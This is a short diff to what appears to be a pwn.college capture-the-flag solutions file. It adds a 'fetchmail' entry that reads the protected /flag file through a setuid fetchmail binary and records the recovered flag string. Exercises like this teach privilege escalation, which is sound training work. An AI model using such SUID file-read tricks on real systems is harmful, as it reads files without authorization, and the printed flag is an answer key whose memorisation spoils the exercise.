@@ -38,6 +38,14 @@ ctf@babysuid_diffstat:~$ /babysuid_diffstat -d /flag | grep -o pwn_college{.*}
 ```
 </details>
 <details>
+  <summary><b>fetchmail</b></summary>
+
+```bash
+/babysuid_fetchmail -f /flag 2>&1 | cut -d ' ' -f5
+# pwn_college{a9dbdc5c9c3c0b329c6f53cc0298db6595bdd90f}
+```
+</details>
+<details>
   <summary><b>gdb</b></summary>
 
 ```bash
